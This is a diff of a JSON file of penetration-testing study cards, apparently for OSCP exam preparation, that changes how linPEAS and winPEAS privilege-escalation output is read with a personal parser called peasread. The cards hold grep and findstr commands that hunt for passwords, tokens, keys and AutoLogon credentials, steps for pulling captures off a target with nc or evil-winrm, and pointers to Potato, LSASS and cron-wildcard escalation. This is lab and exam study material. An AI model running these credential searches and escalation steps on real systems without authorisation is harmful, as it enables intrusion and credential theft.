@@ -12245,7 +12245,7 @@
     "why": "the output, section by section, routed to its card"
    }
   ],
-  "install": "peasread is your own tool (~/.local/bin/peasread); copy the PEAS output back to Kali first (evil-winrm download, or scp / nc)."
+  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py."
  },
  {
   "id": "v4-lpe-read",
@@ -12258,6 +12258,10 @@
   "objective": "Turn a linPEAS dump into at most three leads, each on the card that exploits it, without reading the whole file.",
   "commands": [
    {
+    "cmd": "cd ~/evil && peasread linpeas-output.txt",
+    "explanation": "[KALI] Read it with peasread 2.0 first: CHECK THESE FIRST lists readable keys, dropped files, users who can reach root, sudo and SUID hits, each with the next command; kernel CVEs come last as the last resort. The greps below are the on-target fallback when the file never made it back"
+   },
+   {
     "cmd": "grep -nE '95%|99%' /tmp/linpeas-output.txt | head -40",
     "explanation": "The banners first. linPEAS marks the few findings it rates as near-certain privesc; one of these is usually the box"
    },
@@ -12268,16 +12272,16 @@
    {
     "cmd": "grep -nEi 'cron|timer|writable|\\*' /tmp/linpeas-output.txt | grep -vE '^.*#' | head -40",
     "explanation": "Cron, systemd timers and writable scripts or paths they call; a wildcard in a root cron is the tar trick. If cron looks empty, pspy shows what really runs"
-   },
-   {
-    "cmd": "grep -nEi 'password|passwd|secret|key|token|\\.conf|\\.env|\\.git|backup|\\.bak' /tmp/linpeas-output.txt | head -40",
-    "explanation": "Credentials: config files, .env and database settings in the web root, backups, history, keys. A password beats an exploit and usually reuses"
    }
   ],
   "alternatives": [
    {
-    "cmd": "peasread linpeas-output.txt",
-    "explanation": "[KALI] After copying /tmp/linpeas-output.txt back: your parser prints the [RED] and 95% findings first"
+    "cmd": "cd ~/evil && peasread linpeas-output.txt --top 50 && xdg-open linpeas-output.html",
+    "explanation": "[KALI] The same read plus the fifty strongest red lines, and the offline HTML report in the browser"
+   },
+   {
+    "cmd": "grep -nEi 'password|passwd|secret|key|token|\\.conf|\\.env|\\.git|backup|\\.bak' /tmp/linpeas-output.txt | head -40",
+    "explanation": "On the target, no transfer: credentials, config files, backups and keys from the raw capture"
    },
    {
     "cmd": "sudo -l",
@@ -12430,7 +12434,7 @@
   ],
   "tools": [],
   "links": [],
-  "install": "peasread is your own tool (~/.local/bin/peasread); copy the PEAS output back to Kali first (evil-winrm download, or scp / nc)."
+  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py."
  },
  {
   "id": "v3-sa-29",
@@ -14963,8 +14967,12 @@
   ],
   "alternatives": [
    {
+    "cmd": "download C:\\Windows\\Temp\\wp.txt wp.txt",
+    "explanation": "Inside evil-winrm: pull the capture back to Kali. From a plain shell use the nc or smbserver route on the File Transfers card"
+   },
+   {
     "cmd": "peasread wp.txt",
-    "explanation": "[KALI] Copy wp.txt back and read it with your own parser: token privileges, AlwaysInstallElevated, AutoLogon, unquoted and modifiable services and PowerShell history come first with the next command, plus an offline HTML report. It reads PowerShell and cmd captures that the PEASS-ng peas2json parser crashes on"
+    "explanation": "[KALI] peasread 2.0 on the capture: token privileges, AlwaysInstallElevated, AutoLogon, unquoted and modifiable services, DLL hijack folders, PowerShell history and stored credentials first, each with the next command. It reads PowerShell and cmd captures that the PEASS-ng parsers crash on"
    },
    {
     "cmd": "C:\\Windows\\Temp\\wp.exe fast > C:\\Windows\\Temp\\wp.txt",
@@ -15000,7 +15008,7 @@
     "why": "the output, section by section, routed to its card"
    }
   ],
-  "install": "peasread is your own tool (~/.local/bin/peasread); copy the PEAS output back to Kali first (evil-winrm download, or scp / nc)."
+  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py."
  },
  {
   "id": "v4-wpe-read",
@@ -15013,6 +15021,10 @@
   "objective": "Turn a winPEAS dump into at most three leads, each on the card that exploits it, without reading the whole file.",
   "commands": [
    {
+    "cmd": "peasread wp.txt",
+    "explanation": "[KALI] After evil-winrm download C:\\Windows\\Temp\\wp.txt wp.txt: CHECK THESE FIRST ranks the Windows leads with the card each one belongs to. The findstr lines below are the on-target fallback"
+   },
+   {
     "cmd": "findstr /i /c:\"SeImpersonate\" /c:\"SeAssignPrimary\" /c:\"SeBackup\" /c:\"SeRestore\" /c:\"SeDebug\" /c:\"SeLoadDriver\" C:\\Windows\\Temp\\wp.txt",
     "explanation": "Token privileges first - the fastest wins on the exam. SeImpersonate or SeAssignPrimary: Potatoes. SeBackup/SeRestore: the hives card. SeDebug: LSASS. SeLoadDriver: the driver card"
    },
@@ -15023,16 +15035,16 @@
    {
     "cmd": "findstr /i /c:\"password\" /c:\"cmdkey\" /c:\"DefaultPassword\" /c:\"autologon\" /c:\"PSReadline\" /c:\"Credentials\" C:\\Windows\\Temp\\wp.txt",
     "explanation": "Credentials: autologon, Credential Manager, PowerShell history and transcripts, config files. A credential beats an exploit - it is quieter and it usually reuses"
-   },
-   {
-    "cmd": "findstr /i /c:\"127.0.0.1\" /c:\"0.0.0.0\" /c:\"Scheduled\" /c:\"Installed\" C:\\Windows\\Temp\\wp.txt",
-    "explanation": "Then position: localhost-only listeners (tunnel them), scheduled tasks with a writable target, and installed software with a version worth a searchsploit"
    }
   ],
   "alternatives": [
    {
-    "cmd": "peasread wp.txt",
-    "explanation": "On Kali, on the saved output: your parser prints the [RED] and 95% findings first, then writes clean text, JSON and an offline HTML report next to the file. Read that, not the raw wall"
+    "cmd": "peasread wp.txt --top 50 && xdg-open wp.html",
+    "explanation": "[KALI] With the fifty strongest red lines and the offline HTML report"
+   },
+   {
+    "cmd": "findstr /i /c:\"127.0.0.1\" /c:\"0.0.0.0\" /c:\"Scheduled\" /c:\"Installed\" C:\\Windows\\Temp\\wp.txt",
+    "explanation": "On the target: internal listeners, scheduled tasks and installed software from the raw capture"
    },
    {
     "cmd": "whoami /priv",
@@ -15170,7 +15182,7 @@
   ],
   "tools": [],
   "links": [],
-  "install": "peasread is your own tool (~/.local/bin/peasread); copy the PEAS output back to Kali first (evil-winrm download, or scp / nc)."
+  "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py."
  },
  {
   "id": "v3-sa-38",
